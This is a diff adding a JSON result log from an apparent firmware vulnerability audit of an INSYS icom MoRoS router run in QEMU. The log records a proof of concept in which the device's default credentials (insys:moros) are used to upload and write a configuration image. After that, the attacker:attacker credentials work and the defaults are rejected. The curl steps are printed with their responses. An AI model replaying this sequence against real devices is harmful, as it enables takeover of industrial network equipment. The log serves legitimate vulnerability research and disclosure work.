@@ -1,0 +1,143 @@
+{
+  "host_port": 39425,
+  "guest": "192.168.1.1:80",
+  "config_sha256": "7cd9faf4fa1ab71f8567ee9e51a56544ab2d2043f09533ebcf4b10108f26cf74",
+  "config_bytes": 18000,
+  "config_header": "Salted__",
+  "qemu": "qemu-system-arm -name B06-06-poc -M virt,highmem=off -cpu cortex-a15 -accel tcg -smp 1 -m 256M -display none -monitor none -serial stdio -no-user-config -nodefaults -pidfile $HOME/FirmwareUpdateAudit/cve_reports/INSYS_icom/MoRoS2_MLR2_RSM__B06-06/_work/run5/qemu.pid -kernel $HOME/FirmwareUpdateAudit/cve_reports/INSYS_icom/MoRoS2_MLR2_RSM__B06-06/_work/lab/zImage -initrd $HOME/FirmwareUpdateAudit/cve_reports/INSYS_icom/MoRoS2_MLR2_RSM__B06-06/_work/lab/lab.cpio -append 'console=ttyAMA0,115200 rdinit=/init-lab loglevel=7 user_debug=8 panic=2 \"mtdparts=mtdram test device:128k(reserved),512k(boot),4096k(system),3072k(cramfs),4096k(config),512k(oem),512k(data),1024k(swap),1024k(log),2048k(app),4096k(update),1024k(appvar),2048k(oldapp),512k(sandbase),512k(sanduser),512k(sandlog),-(rest)\"' -netdev user,id=wan,restrict=on,net=192.168.2.0/24 -device virtio-net-device,netdev=wan,mac=52:54:00:06:06:02 -netdev user,id=lan,restrict=on,net=192.168.1.0/24,hostfwd=tcp:127.0.0.1:39425-192.168.1.1:80 -device virtio-net-device,netdev=lan,mac=52:54:00:06:06:01",
+  "steps": [
+    {
+      "tag": "01_get_noauth",
+      "curl": "http://127.0.0.1:39425/cgi_s_index",
+      "exit": 0,
+      "status": "HTTP/1.1 401 Unauthorized",
+      "bytes": 561,
+      "keys": [
+        "401 Unauthorized"
+      ],
+      "elapsed": 22.0
+    },
+    {
+      "tag": "02_get_default_creds",
+      "curl": "-u insys:moros http://127.0.0.1:39425/cgi_s_index",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 4839,
+      "keys": [
+        "200 OK",
+        "index.cgi",
+        "<form"
+      ],
+      "elapsed": 22.1
+    },
+    {
+      "tag": "03a_upload_file_only",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 2915,
+      "keys": [
+        "200 OK"
+      ],
+      "elapsed": 22.4
+    },
+    {
+      "tag": "03b_upload_all_fields",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 2915,
+      "keys": [
+        "200 OK"
+      ],
+      "elapsed": 22.5
+    },
+    {
+      "tag": "03c_upload_no_ctype",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 2915,
+      "keys": [
+        "200 OK"
+      ],
+      "elapsed": 22.6
+    },
+    {
+      "tag": "03d_upload_ff_boundary",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 2915,
+      "keys": [
+        "200 OK"
+      ],
+      "elapsed": 22.8
+    },
+    {
+      "tag": "03e_upload_curl_boundary",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 2915,
+      "keys": [
+        "200 OK"
+      ],
+      "elapsed": 22.9
+    },
+    {
+      "tag": "03f_upload_name_update",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 2915,
+      "keys": [
+        "200 OK"
+      ],
+      "elapsed": 23.0
+    },
+    {
+      "tag": "04_confirm_write_image",
+      "curl": "-u insys:moros -d type=c http://127.0.0.1:39425/cgi_c_write_image",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 3090,
+      "keys": [
+        "200 OK",
+        "index.cgi",
+        "<form"
+      ],
+      "elapsed": 40.5
+    },
+    {
+      "tag": "05_apply_default_creds",
+      "curl": "-u insys:moros http://127.0.0.1:39425/cgi_s_index",
+      "exit": 0,
+      "status": "HTTP/1.1 401 Unauthorized",
+      "bytes": 561,
+      "keys": [
+        "401 Unauthorized"
+      ],
+      "elapsed": 50.7
+    },
+    {
+      "tag": "06_apply_attacker_creds",
+      "curl": "-u attacker:attacker http://127.0.0.1:39425/cgi_s_index",
+      "exit": 0,
+      "status": "HTTP/1.0 200 OK",
+      "bytes": 4636,
+      "keys": [
+        "200 OK",
+        "index.cgi",
+        "<form"
+      ],
+      "elapsed": 50.7
+    }
+  ],
+  "lab": {},
+  "t0": 6978608.65820144,
+  "pid": 1830745,
+  "uploaded_through_cgi": false,
+  "staged_in_guest": true,
+  "qemu_exit": 0,
+  "elapsed": 200.5,
+  "markers_seen": [
+    "after",
+    "apply",
+    "boot1"
+  ]
+}
